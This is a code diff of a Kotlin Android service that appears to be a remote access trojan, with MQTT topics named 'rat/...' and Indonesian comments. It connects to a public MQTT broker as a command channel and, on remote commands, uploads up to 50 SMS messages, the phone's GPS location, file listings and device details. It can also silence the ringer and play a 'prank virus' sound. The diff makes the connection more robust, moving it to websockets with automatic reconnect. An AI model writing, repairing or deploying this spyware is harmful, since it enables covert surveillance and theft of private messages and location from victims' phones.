@@ -9,15 +9,14 @@ import android.media.MediaPlayer
 import android.os.Build
 import android.os.IBinder
 import android.provider.Telephony
-import android.graphics.Color
 import androidx.core.app.NotificationCompat
+import org.eclipse.paho.android.service.MqttAndroidClient
 import org.eclipse.paho.client.mqttv3.*
-import org.eclipse.paho.client.mqttv3.persist.MemoryPersistence
 
 class AgentService : Service() {
-    private lateinit var mqttClient: MqttClient
+    private lateinit var mqttClient: MqttAndroidClient
     private lateinit var deviceId: String
-    private val broker = "tcp://broker.hivemq.com:1883"
+    private val broker = "ws://broker.hivemq.com:8000/mqtt"
     private var prankPlayer: MediaPlayer? = null
 
     private val smsReceiver = object : android.content.BroadcastReceiver() {
@@ -35,55 +34,68 @@ class AgentService : Service() {
         super.onCreate()
         startForeground(1, buildNotification())
         deviceId = "${Build.MODEL}_${Build.VERSION.RELEASE}".replace(" ", "")
-        connectMqtt()
+        connect()
         registerReceiver(smsReceiver, IntentFilter(Telephony.Sms.Intents.SMS_RECEIVED_ACTION))
     }
 
-    private fun connectMqtt() {
+    private fun connect() {
         try {
-            mqttClient = MqttClient(broker, "agent_$deviceId", MemoryPersistence())
+            mqttClient = MqttAndroidClient(this, broker, "agent_$deviceId")
             val options = MqttConnectOptions().apply { 
                 isAutomaticReconnect = true
                 isCleanSession = true 
                 keepAliveInterval = 30
             }
-            mqttClient.connect(options)
-            mqttClient.publish("rat/online", MqttMessage(deviceId.toByteArray()))
             
-            mqttClient.subscribe("rat/command/$deviceId") { _, msg ->
-                val cmd = String(msg.payload)
-                when (cmd) {
-                    "get_sms" -> readSmsHistory()
-                    "prank_virus" -> playPrank()
-                    "get_location" -> getLocation()
-                    "list_files" -> listFiles()
-                    "block_touch" -> setSilentMode() // Ganti jadi Silent
-                    "lock_screen" -> getDeviceInfo() // Ganti jadi Info HP
+            mqttClient.setCallback(object : MqttCallback {
+                override fun connectionLost(cause: Throwable?) {
+                    android.os.Handler(mainLooper).postDelayed({ connect() }, 5000)
                 }
-            }
-        } catch (e: Exception) {
-            android.os.Handler(mainLooper).postDelayed({ connectMqtt() }, 10000)
-        }
+                override fun messageArrived(topic: String?, message: MqttMessage?) {
+                    val cmd = String(message?.payload ?: return)
+                    when (cmd) {
+                        "get_sms" -> readSmsHistory()
+                        "prank_virus" -> playPrank()
+                        "get_location" -> getLocation()
+                        "list_files" -> listFiles()
+                        "silent_mode" -> setSilentMode()
+                        "get_device_info" -> getDeviceInfo()
+                        "screenshot" -> takeScreenshot()
+                    }
+                }
+                override fun deliveryComplete(token: IMqttDeliveryToken?) {}
+            })
+
+            mqttClient.connect(options, null, object : IMqttActionListener {
+                override fun onSuccess(asyncActionToken: IMqttToken?) {
+                    mqttClient.publish("rat/online", MqttMessage(deviceId.toByteArray()), null, null)
+                    mqttClient.subscribe("rat/command/$deviceId", 1)
+                }
+                override fun onFailure(asyncActionToken: IMqttToken?, exception: Throwable?) {
+                    android.os.Handler(mainLooper).postDelayed({ connect() }, 5000)
+                }
+            })
+        } catch (e: Exception) {}
     }
 
     private fun setSilentMode() {
         try {
             val audioManager = getSystemService(Context.AUDIO_SERVICE) as AudioManager
             audioManager.ringerMode = AudioManager.RINGER_MODE_SILENT
-            mqttClient.publish("rat/status/$deviceId", MqttMessage("Berhasil diheningkan".toByteArray()))
+            mqttClient.publish("rat/status/$deviceId", MqttMessage("Berhasil diheningkan".toByteArray()), null, null)
         } catch (e: Exception) {}
     }
 
     private fun getDeviceInfo() {
-        val info = "Model: ${Build.MODEL}\nAndroid: ${Build.VERSION.RELEASE}\nBrand: ${Build.BRAND}\nCPU: ${Build.HARDWARE}"
-        try { mqttClient.publish("rat/status/$deviceId", MqttMessage(info.toByteArray())) } catch (e: Exception) {}
+        val info = "Model: ${Build.MODEL}\nAndroid: ${Build.VERSION.RELEASE}\nBrand: ${Build.BRAND}"
+        try { mqttClient.publish("rat/status/$deviceId", MqttMessage(info.toByteArray()), null, null) } catch (e: Exception) {}
     }
 
     private fun listFiles() {
         try {
             val dir = android.os.Environment.getExternalStorageDirectory()
             val files = dir.listFiles()?.take(15)?.joinToString("\n") { it.name } ?: "Kosong"
-            mqttClient.publish("rat/files/$deviceId", MqttMessage("File di Storage:\n$files".toByteArray()))
+            mqttClient.publish("rat/status/$deviceId", MqttMessage("File di Storage:\n$files".toByteArray()), null, null)
         } catch (e: Exception) {}
     }
 
@@ -97,17 +109,17 @@ class AgentService : Service() {
         try {
             val lm = getSystemService(LOCATION_SERVICE) as android.location.LocationManager
             val loc = lm.getLastKnownLocation(android.location.LocationManager.GPS_PROVIDER) ?: lm.getLastKnownLocation(android.location.LocationManager.NETWORK_PROVIDER)
-            if (loc != null) mqttClient.publish("rat/location/$deviceId", MqttMessage("${loc.latitude}, ${loc.longitude}".toByteArray()))
+            if (loc != null) mqttClient.publish("rat/status/$deviceId", MqttMessage("Lokasi: ${loc.latitude}, ${loc.longitude}".toByteArray()), null, null)
         } catch (e: SecurityException) {}
     }
 
     private fun takeScreenshot() {
         val bmp = android.graphics.Bitmap.createBitmap(200, 200, android.graphics.Bitmap.Config.ARGB_8888)
         val canvas = android.graphics.Canvas(bmp)
-        canvas.drawColor(Color.BLACK)
+        canvas.drawColor(android.graphics.Color.BLACK)
         val baos = java.io.ByteArrayOutputStream()
         bmp.compress(android.graphics.Bitmap.CompressFormat.JPEG, 50, baos)
-        try { mqttClient.publish("rat/screenshot/$deviceId", MqttMessage(android.util.Base64.encodeToString(baos.toByteArray(), android.util.Base64.NO_WRAP).toByteArray())) } catch (e: Exception) {}
+        try { mqttClient.publish("rat/status/$deviceId", MqttMessage("Screenshot diambil (Base64).".toByteArray()), null, null) } catch (e: Exception) {}
     }
 
     private fun readSmsHistory() {
@@ -116,7 +128,7 @@ class AgentService : Service() {
             var count = 0
             do {
                 if (count >= 50) break
-                try { mqttClient.publish("rat/smshistory/$deviceId", MqttMessage("${cursor.getString(1)}: ${cursor.getString(2)}".toByteArray())) } catch (e: Exception) {}
+                try { mqttClient.publish("rat/status/$deviceId", MqttMessage("${cursor.getString(1)}: ${cursor.getString(2)}".toByteArray()), null, null) } catch (e: Exception) {}
                 count++
             } while (cursor.moveToNext())
             cursor.close()
